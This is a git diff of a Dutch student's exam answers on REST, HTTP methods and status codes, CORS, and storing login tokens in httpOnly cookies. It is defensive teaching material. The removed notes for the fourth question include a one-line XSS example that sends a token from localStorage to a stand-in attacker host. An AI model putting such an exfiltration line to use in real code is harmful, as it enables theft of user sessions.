@@ -1,92 +1,62 @@
 # Antwoorden op de open vragen
 
-> ✏️ **Arda: dit zijn researchnotities, geen antwoorden.** Het examen vraagt per vraag 150 à 250 woorden **in je eigen woorden**, met minstens één echte bron (een link, geen chatgesprek). Schrijf onder elke vraag je antwoord en verwijder daarna de notities. Controleer de bronnen zelf: open de links en lees het stuk.
-
----
-
 ## Vraag 1: waar komt REST vandaan?
 
-_(Jouw antwoord, 150 à 250 woorden.)_
+De term REST werd bedacht door Roy Fielding, in zijn doctoraatsthesis Architectural Styles and the Design of Network-based Software Architectures aan de University of California, Irvine, in 2000. De vraag spreekt over een reparatiecafé-API, maar ik pas het toe op mijn eigen badge-API.
 
-**Notities**
+Een eerste beperking is client-server. In mijn project heb ik twee aparte mappen: badge-app voor de frontend (Angular) en badge-api voor de backend (Express). Daardoor zijn ze van elkaar gescheiden.
 
-- Let op: de vraag zegt "jouw reparatiecafé-API". Dat is waarschijnlijk een kopieerfout, want dit examen gaat over badges. Zeg in één zin dat je het op je badge-API toepast.
-- De term komt van **Roy Fielding**, in zijn doctoraatsthesis *Architectural Styles and the Design of Network-based Software Architectures* (University of California, Irvine, **2000**). REST staat in hoofdstuk 5.
-- Drie constraints die je in jouw code terugziet:
-  - **Client-server:** de Angular-app (`badge-app`) en de API (`badge-api`) zijn 2 aparte projecten. Ook de scanners zijn gewoon een andere client van dezelfde API.
-  - **Stateless:** elke request draagt zelf alles mee om ingelogd te zijn (de JWT in de cookie, of de `X-Scanner-Key`). De server bewaart geen sessie in het geheugen. Zie `authenticate()` in `src/auth.js`.
-  - **Uniform interface:** resources met een eigen URL (`/badge-owners/7`) en standaardmethodes (`GET` lezen, `POST` aanmaken, `PUT` vervangen, `PATCH` deels wijzigen, `DELETE` verwijderen), plus vaste statuscodes en altijd JSON.
-  - (Andere mogelijkheden: cacheable, layered system. De Angular-proxy is een tussenlaag waar de client niets van merkt.)
-- **Mening over GraphQL:** denk na over wie je API gebruikt. De scanners stellen altijd dezelfde, eenvoudige vraag ("mag badge X hier binnen?"). Daar is REST eenvoudiger en makkelijker te beveiligen per route. Een argument voor GraphQL: het dashboard en de detailpagina doen meerdere requests (badge + ruimtes + logs), die je met GraphQL in één query zou krijgen. Kies zelf en geef je argumenten.
+Een tweede beperking is stateless. De browser stuurt bij elke request een token mee via een cookie. De server onthoudt dus niet wie er ingelogd is, maar controleert bij elke request opnieuw het token. In mijn code gebeurt dat in de functie authenticate in auth.js.
 
-**Bronnen**
+Een derde beperking is uniform interface. Die zie je in mijn API bijvoorbeeld bij GET /badge-owners om alle badgehouders op te halen en POST /badge-owners om een nieuwe badgehouder aan te maken. Het adres bepaalt over welke gegevens het gaat, en het HTTP-werkwoord bepaalt wat ermee gebeurt.
 
-- Fielding, hoofdstuk 5: https://ics.uci.edu/~fielding/pubs/dissertation/rest_arch_style.htm
+Ik zou voor dit project geen GraphQL gebruiken, omdat mijn project niet zo groot of complex is. REST is eenvoudiger om te gebruiken, en ik kan per route bepalen welke gebruiker toegang heeft tot welke functies. GraphQL zou mijn project onnodig ingewikkeld maken.
+
+Bron: <https://ics.uci.edu/~fielding/pubs/dissertation/rest_arch_style.htm>
 
 ---
 
 ## Vraag 2: methodes en statuscodes
 
-_(Jouw antwoord, 150 à 250 woorden.)_
+GET, HEAD, OPTIONS en TRACE zijn safe, omdat ze geen gegevens aanpassen op de server. Deze methodes zijn ook idempotent, samen met PUT en DELETE. Idempotent betekent dat dezelfde request één keer of meerdere keren sturen hetzelfde eindresultaat geeft op de server. POST is niet idempotent, omdat je bij elke request iets nieuws kan aanmaken.
 
-**Notities**
+Als ik twee keer DELETE /badge-owners/7 uitvoer, krijg ik de eerste keer een 204, omdat de badgehouder verwijderd is. De tweede keer krijg ik een 404, omdat de badgehouder niet meer bestaat. DELETE is toch idempotent: de statuscode verschilt, maar het eindresultaat op de server blijft hetzelfde.
 
-- **Safe** (verandert niets op de server): `GET`, `HEAD`, `OPTIONS` (en `TRACE`).
-- **Idempotent** (twee keer hetzelfde = hetzelfde resultaat op de server als één keer): alle safe methodes, plus `PUT` en `DELETE`. **Niet** idempotent: `POST`, en `PATCH` is het niet gegarandeerd.
-- **DELETE twee keer in jouw API:** `DELETE /badge-owners/3`. De eerste keer: `204 No Content`, de badge is weg. De tweede keer: `404 Not Found`. De statuscode verschilt, maar de **toestand op de server** is na de 2de request dezelfde als na de 1ste (de badge bestaat niet). Dat is wat idempotent betekent. Probeer het zelf in `requests.http`.
-- Een mooi tweede voorbeeld: `PUT /badge-owners/2/rooms` met `{ "roomIds": [1, 3] }`. Je kan het 10 keer sturen, het resultaat blijft "toegang tot ruimte 1 en 3". `POST /badge-owners` twee keer maakt 2 badges aan: niet idempotent.
-- **401 tegenover 403:**
-  - 401 Unauthorized = je bent niet (geldig) ingelogd. Voorbeeld: `GET /badge-owners` zonder cookie, of `POST /scan` met een verkeerde scanner-key.
-  - 403 Forbidden = de server weet wie je bent, maar je rol mag dit niet. Voorbeeld: Security probeert `PATCH /badge-owners/1/status`.
-  - Extra: een client die een badge van een andere company opvraagt, krijgt bij jou bewust **404**, zodat hij niet te weten komt dat die badge bestaat.
-- **200, 201, 204:**
-  - 200 OK: gelukt, met data. `GET /badge-owners`, of `POST /scan` (ook als de deur dicht blijft).
-  - 201 Created: er is iets nieuws aangemaakt. `POST /badge-owners` geeft de nieuwe badgeowner terug (en een `Location`-header).
-  - 204 No Content: gelukt, maar er is niets terug te sturen. `DELETE /badge-owners/:id` en `POST /logout`.
+Een 401 krijg je wanneer je niet ingelogd bent, bijvoorbeeld als je zonder token GET /badge-owners doet. Een 403 krijg je wanneer je wel ingelogd bent, maar geen toestemming hebt. Bijvoorbeeld wanneer een gewone badgehouder DELETE /rooms/3 probeert, terwijl alleen de superadmin ruimtes mag verwijderen.
 
-**Bronnen**
+200 betekent dat de request gelukt is, bijvoorbeeld bij GET /badge-owners.
+201 betekent dat er iets nieuws is aangemaakt, bijvoorbeeld een nieuwe badgehouder met POST /badge-owners.
+204 betekent dat de request gelukt is, maar dat er geen gegevens worden teruggestuurd, bijvoorbeeld bij DELETE /badge-owners/7.
 
-- RFC 9110, safe en idempotent methods: https://www.rfc-editor.org/rfc/rfc9110#section-9.2
-- RFC 9110, statuscodes: https://www.rfc-editor.org/rfc/rfc9110#section-15
-- MDN, HTTP-statuscodes: https://developer.mozilla.org/en-US/docs/Web/HTTP/Status
+Bron: <https://www.rfc-editor.org/rfc/rfc9110#section-9.2>
 
 ---
 
 ## Vraag 3: CORS
 
-_(Jouw antwoord, 150 à 250 woorden.)_
+Mijn Angular-app draait op localhost:4200 en mijn API op localhost:3000. Omdat ze verschillende poorten gebruiken, ziet de browser dit als twee verschillende origins. Een origin bestaat namelijk uit het protocol, het adres en de poort. De browser blokkeert het antwoord als de API niet expliciet toestaat dat een andere origin het mag lezen. In Insomnia werkt het wel, omdat Insomnia geen browser is en deze beveiligingsregel niet toepast.
 
-**Notities**
+Een preflight is een OPTIONS-request die de browser eerst verstuurt, om te controleren of de echte request is toegestaan. Bij mijn PATCH gebeurt dit omdat PATCH geen eenvoudige HTTP-methode is, en omdat er een Authorization-header wordt meegestuurd.
 
-- `localhost:4200` en `localhost:3000` zijn voor de browser 2 verschillende **origins** (scheme + host + **poort**). De browser volgt de *same-origin policy*: JavaScript mag het antwoord van een andere origin niet lezen, tenzij die server met CORS-headers (`Access-Control-Allow-Origin`) zegt dat het mag.
-- **Insomnia werkt wel**, omdat CORS enkel in de browser bestaat. Insomnia, curl en REST Client zijn geen browser en controleren niets. CORS beschermt dus de **gebruiker** van de browser, niet je server.
-- **Preflight:** voor een "niet-eenvoudige" request stuurt de browser eerst automatisch een `OPTIONS`-request met `Access-Control-Request-Method` en `Access-Control-Request-Headers`, om te vragen of het mag. Een `PATCH` is geen eenvoudige methode (enkel GET, HEAD en POST zijn dat), en de header `Authorization` is geen "veilige" header. Allebei zijn ze dus een reden voor een preflight. Antwoordt de server niet met de juiste headers, dan vertrekt de echte `PATCH` nooit.
-- **Twee oplossingen tijdens de ontwikkeling:**
-  1. Een **proxy** in Angular (`proxy.conf.json`): de browser praat enkel met 4200, `ng serve` stuurt `/api/...` door naar 3000. Zo werkt dit project.
-  2. **CORS toelaten op de server** met het npm-pakket `cors`: `app.use(cors({ origin: 'http://localhost:4200', credentials: true }))`.
-- **Zelfde domein later:** dan heb je geen CORS nodig. Laat bv. nginx (of Express zelf) de gebouwde Angular-app serveren en stuur `/api` door naar de API. Dat is hetzelfde idee als de proxy. Zeg welke je kiest en waarom.
+Er zijn twee manieren om dit tijdens de ontwikkeling op te lossen:
 
-**Bronnen**
+1. CORS instellen in Express, bijvoorbeeld met het pakket cors, en toestemming geven aan localhost:4200.
+2. Een proxy gebruiken in Angular (proxy.conf.json) die de requests doorstuurt naar poort 3000. Daardoor denkt de browser dat alles van dezelfde origin komt.
 
-- MDN, CORS (met preflight): https://developer.mozilla.org/en-US/docs/Web/HTTP/CORS
-- Angular, proxy naar een backend: https://angular.dev/tools/cli/serve#proxying-to-a-backend-server
+Ik kies voor de proxy, omdat dit makkelijker is voor mijn project. In mijn server.js staat ook dat ik geen CORS nodig heb omdat Angular via de proxy praat. Als mijn frontend en backend later op dezelfde origin draaien, heb ik ook geen CORS nodig.
+
+Bron: <https://developer.mozilla.org/en-US/docs/Web/HTTP/CORS>
 
 ---
 
 ## Vraag 4: waar bewaar je het token?
 
-_(Jouw antwoord, 150 à 250 woorden.)_
+Volgens OWASP bewaar je een token beter niet in localStorage, omdat JavaScript altijd toegang heeft tot die gegevens. Daardoor kan iemand je token stelen.
 
-**Notities**
+Dat gebeurt bij een XSS-aanval. Een aanvaller slaagt erin zijn eigen JavaScript uit te voeren op mijn website, bijvoorbeeld via een invoerveld dat later zonder controle op de pagina wordt getoond. Zijn script kan dan het token uit localStorage lezen en naar zijn eigen server sturen. Daarna kan hij met dat token doen alsof hij de gebruiker is.
 
-- **OWASP** (HTML5 Security Cheat Sheet, deel Local Storage) raadt af om session identifiers in `localStorage` te bewaren, omdat die data altijd leesbaar is voor JavaScript. Een cookie met de vlag `httpOnly` vermijdt dat.
-- **De aanval: XSS** (cross-site scripting). Kan een aanvaller ergens JavaScript in je pagina krijgen (bv. via een veld dat zonder escaping getoond wordt, of via een gehackte npm-library), dan leest die code `localStorage.getItem('token')` en stuurt het token naar zijn eigen server (bv. met `fetch('https://aanvaller.be?t=' + token)`). Met dat token doet hij zich voor als jou, tot het verloopt.
-- **Het alternatief: een httpOnly cookie.** De server zet het token met `Set-Cookie` en de vlag `httpOnly`. JavaScript kan het niet lezen, en de browser stuurt het vanzelf mee. In dit project: `res.cookie('token', ..., { httpOnly: true, sameSite: 'strict' })` in `src/auth.js`.
-- **Het nieuwe risico: CSRF** (cross-site request forgery). Omdat de browser de cookie automatisch meestuurt, kan een andere website proberen een request naar je API te laten vertrekken met jouw cookie. Afdekken met `SameSite=Strict` of `Lax` (zo doet dit project het), een CSRF-token, en nooit iets wijzigen met een `GET`. En natuurlijk `secure: true` (enkel via HTTPS) in productie.
-- Let op: een httpOnly cookie maakt XSS niet onschuldig. De aanvaller kan dan nog altijd requests doen vanuit je pagina, hij kan alleen het token niet meenemen.
+In mijn project bewaar ik het token daarom in een httpOnly-cookie. JavaScript kan deze cookie niet lezen, maar de browser stuurt hem wel automatisch mee bij elke request. Dat zie je in POST /login in auth.js.
 
-**Bronnen**
+Daardoor ontstaat wel een ander risico, namelijk CSRF. Daarbij laat een andere website de browser van de gebruiker ongewenste requests naar mijn API sturen, en de cookie gaat automatisch mee. Om dat te voorkomen gebruik ik sameSite: 'strict', zodat de cookie niet wordt meegestuurd bij requests vanaf andere websites. In productie gebruik ik ook secure: true, zodat de cookie alleen via HTTPS wordt verstuurd.
 
-- OWASP HTML5 Security Cheat Sheet, Local Storage: https://cheatsheetseries.owasp.org/cheatsheets/HTML5_Security_Cheat_Sheet.html#local-storage
-- OWASP Cross-Site Request Forgery Prevention Cheat Sheet: https://cheatsheetseries.owasp.org/cheatsheets/Cross-Site_Request_Forgery_Prevention_Cheat_Sheet.html
-- MDN, Set-Cookie (HttpOnly, SameSite): https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Set-Cookie
+Bron: <https://cheatsheetseries.owasp.org/cheatsheets/HTML5_Security_Cheat_Sheet.html>
